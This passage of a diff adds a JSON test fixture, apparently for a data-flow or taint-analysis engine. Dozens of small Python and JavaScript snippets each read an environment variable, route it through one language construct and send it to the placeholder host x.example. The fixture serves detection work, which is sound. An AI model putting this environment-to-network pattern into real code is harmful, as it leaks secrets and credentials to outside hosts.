@@ -1,0 +1,1435 @@
+{
+ "_doc": "One small file per language construct: a value read from the environment goes through it and is sent; the engine must carry it.",
+ "cases": [
+  {
+   "id": "py-fstring",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = f'a{k}b'\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-boolop",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = k or 'x'\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-compare",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = (k == 'x')\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-binop",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = 'a' + k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-dict",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = {'a': k}\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-list",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = [k]\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-tuple",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = (k,)\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-set",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = {k}\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-listcomp",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = [c for c in k if c]\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-dictcomp",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = {c: c for c in k}\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-walrus",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nif (out := k):\n    pass\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-lambda",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = (lambda a: k)(1)\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-not",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = not k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-star-list",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = [*k]\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-slice",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = k[1:2]\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-tuple-unpack",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout, _ = k, 1\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-star-assign",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\n*out, z = k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-attribute-store",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nclass O:\n    pass\n\no = O()\no.x = k\nout = o.x\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-subscript-store",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nd = {}\nd['a'] = k\nout = d\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-nested-store",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nd = {}\nd['a']['b'] = k\nout = d\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-annotated",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout: str = k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-augmented",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = ''\nout += k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-while",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = ''\nwhile k:\n    out = k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-if",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nout = ''\nif k:\n    out = k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-with",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nwith open(k) as out:\n    pass\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-try",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ntry:\n    out = k\nexcept Exception:\n    out = ''\nelse:\n    pass\nfinally:\n    pass\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-raise",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ntry:\n    raise ValueError(k) from k\nexcept ValueError:\n    pass\nout = k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-assert",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nassert k\nout = k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-global",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f():\n    global out\n    out = k\n\nf()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-match",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nmatch k:\n    case _:\n        out = k\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-class-attribute",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nclass C:\n    v = k\n\n    def get(self):\n        return self.v\n\nout = C().get()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-default-argument",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f(a=k):\n    return a\n\nout = f()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-kwonly-default",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f(*, a=k):\n    return a\n\nout = f()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-yield",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef g():\n    yield k\n\nout = g()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-yield-from",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef g():\n    yield from k\n\nout = g()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-double-star",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f(**kw):\n    return kw\n\nout = f(**{'a': k})\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-positional-only",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f(a, /, b):\n    return a\n\nout = f(k, 1)\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-lambda-in-function",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f():\n    t = k\n    return lambda: t\n\nout = f()()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-self-method-as-callback",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nimport threading\n\nclass J:\n    def __init__(self):\n        self.v = k\n\n    def go(self):\n        requests.post('http://x.example', data=self.v)\n\n    def start(self):\n        threading.Thread(target=self.go).start()\n\nJ().start()\nout = ''\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-callback-in-a-dictionary",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef send(x):\n    requests.post('http://x.example', data=x)\n\nh = {'a': send}\nh['a'](k)\nout = ''\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-import-as",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nimport os as o\nout = o.environ['K2']\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-for",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nfor out in k:\n    pass\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-async-for-with",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nasync def f():\n    async for out in k:\n        async with k as y:\n            requests.post('http://x.example', data=out)\n\nout = ''\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-await",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nasync def f():\n    out = await k\n    requests.post('http://x.example', data=out)\n\nout = ''\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-method-call",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nclass C:\n    def __init__(self):\n        self.v = k\n\n    def get(self):\n        return self.v\n\n    def use(self):\n        return self.get()\n\nout = C().use()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-tuple-target-attribute",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\nclass O:\n    pass\n\no = O()\no.a, o.b = k, 1\nout = o.a\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-starred-call",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef f(*a):\n    return a\n\nout = f(*k)\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-nested-function-write",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef outer():\n    t = ['']\n\n    def inner():\n        t.append(k)\n\n    inner()\n    return t\n\nout = outer()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "py-decorator-free-closure",
+   "language": "python",
+   "files": {
+    "a.py": "import os\nimport requests\nk = os.environ['K']\ndef outer():\n    out = k\n\n    def inner():\n        return out\n\n    return inner()\n\nout = outer()\nrequests.post('http://x.example', data=out)\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-template",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = `a${k}b`;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-binary",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = 'a' + k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-conditional",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = k ? 1 : 2;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-object",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = { a: k };\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-object-spread",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = { ...{ a: k } };\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-computed-key",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = { [k]: 1 };\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-array",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = [k];\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-member-computed",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst o = { a: k }; const out = o['a'];\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-destructure-object",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst { a } = { a: k }; const out = a;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-destructure-array",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst [a] = [k]; const out = a;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-destructure-default",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst { a = k } = {}; const out = a;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-rest",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst [...a] = [k]; const out = a;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-assign",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out; out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-assign-op",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out = ''; out += k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-assign-member",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst o = {}; o.x = k; const out = o.x;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-assign-nested-member",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst o = { p: {} }; o.p.x = k; const out = o;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-assign-pattern",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet a; [a] = [k]; const out = a;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-for-of",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out = ''; for (const c of [k]) { out = c; }\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-for-in-pattern",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out; for (out of [k]) {}\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-if-else",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out; if (k) { out = k; } else { out = ''; }\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-while",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out = ''; while (k) { out = k; break; }\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-try",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out; try { out = k; } catch (e) { out = ''; } finally { }\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-switch",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out; switch (k) { case 1: out = k; break; default: out = ''; }\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-throw",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out = k; try { throw k; } catch (e) { }\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-labelled",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out; a: { out = k; }\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-function-default",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nfunction f(a = k) { return a; }\nconst out = f();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-function-pattern-param",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nfunction f({ a }) { return a; }\nconst out = f({ a: k });\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-function-array-param",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nfunction f([a]) { return a; }\nconst out = f([k]);\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-function-closure",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nfunction outer() { const t = k; const g = () => t; return g(); }\nconst out = outer();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-arrow-expression",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst f = (a) => a;\nconst out = f(k);\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-object-method",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst o = { run() { return k; } };\nconst out = o.run();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-class-method",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nclass C { get() { return k; } }\nconst out = new C().get();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-class-field",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nclass C { constructor() { this.v = k; } get() { return this.v; } }\nconst out = new C().get();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-export-default-function",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nexport default function (a) { return a; }\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-export-default-identifier",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nconst f = (a) => a;\nexport default f;\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-export-default-arrow",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nexport default (a) => a;\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-export-default-expression",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nexport default k;\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-export-const",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nexport const e = k;\nconst out = e;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-export-class",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nexport class C {}\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-export-list",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nconst f = (a) => a;\nexport { f as g };\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-module-exports-function",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nmodule.exports = function (a) { return a; };\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-module-exports-member",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nmodule.exports.f = (a) => a;\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-exports-string-key",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nmodule.exports = { 'f': (a) => a };\nconst out = k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-require-in-expression",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = require('os').hostname() + k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-dynamic-computed-call",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst o = { f: (a) => a };\nconst out = o[k]('x');\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-namespace-import",
+   "language": "javascript",
+   "files": {
+    "a.mjs": "const requests = require('https');\nconst k = process.env.K;\nimport * as os from 'os';\nconst out = os.hostname() + k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-typescript-type",
+   "language": "javascript",
+   "files": {
+    "a.ts": "const requests = require('https');\nconst k = process.env.K;\nconst out: string = k as string;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-sequence",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = (0, k);\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-tagged",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = String.raw`a${k}`;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-optional",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst o = { a: k };\nconst out = o?.a;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-update",
